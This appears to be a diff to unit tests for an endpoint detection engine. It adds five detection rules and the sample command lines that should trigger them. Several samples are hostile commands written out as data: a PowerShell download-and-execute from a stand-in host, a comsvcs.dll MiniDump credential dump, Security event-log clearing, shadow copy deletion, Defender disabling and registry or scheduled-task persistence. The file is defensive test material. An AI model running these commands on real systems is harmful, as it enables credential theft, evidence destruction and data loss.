@@ -3,8 +3,10 @@ from datetime import datetime, timezone
 from typing import Any
 from unittest.mock import Mock, patch
 
+from engine.analysis.decision_engine import _RULE_REASONS
 from engine.detection import engine
 from engine.detection.engine import RULES, detect
+from engine.ml.features import RULE_FAMILY_MAP
 from engine.models.detection import Detection, Severity
 from engine.models.event import SecurityEvent
 
@@ -24,7 +26,7 @@ class DetectionRuleTests(unittest.TestCase):
         return [item.rule_id for item in detect(self.make_event(**overrides))]
 
     def test_registry_contains_expected_rules(self) -> None:
-        self.assertEqual(len(RULES), 10)
+        self.assertEqual(len(RULES), 15)
         samples = [
             ("DET-PS-001", {"process": "powershell.exe", "command_line": "powershell -enc AAAA"}),
             ("DET-PS-002", {"process": "powershell.exe", "command_line": "powershell -ep bypass -w hidden"}),
@@ -36,7 +38,14 @@ class DetectionRuleTests(unittest.TestCase):
             ("DET-PERSIST-001", {"process": "schtasks.exe", "command_line": "schtasks /create /tn Update /tr calc.exe"}),
             ("DET-PERSIST-002", {"process": "reg.exe", "command_line": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Update /d calc.exe"}),
             ("DET-DEFENSE-001", {"process": "powershell.exe", "command_line": "powershell Set-MpPreference -DisableRealtimeMonitoring $true"}),
+            ("DET-PS-003", {"process": "powershell.exe", "command_line": "powershell -c iex (irm http://example.invalid/a)"}),
+            ("DET-CRED-002", {"process": "rundll32.exe", "command_line": "rundll32 comsvcs.dll, MiniDump 624 a.dmp full"}),
+            ("DET-DEFENSE-002", {"process": "wevtutil.exe", "command_line": "wevtutil cl Security"}),
+            ("DET-DEFENSE-003", {"process": "update.exe", "original_file_name": "PowerShell.EXE"}),
+            ("DET-IMPACT-001", {"process": "vssadmin.exe", "command_line": "vssadmin delete shadows /all"}),
         ]
+        self.assertEqual({rule for rule, _ in samples}, set(RULE_FAMILY_MAP))
+        self.assertEqual({rule for rule, _ in samples}, set(_RULE_REASONS))
         for expected, event in samples:
             with self.subTest(rule=expected):
                 self.assertIn(expected, self.rule_ids(**event))
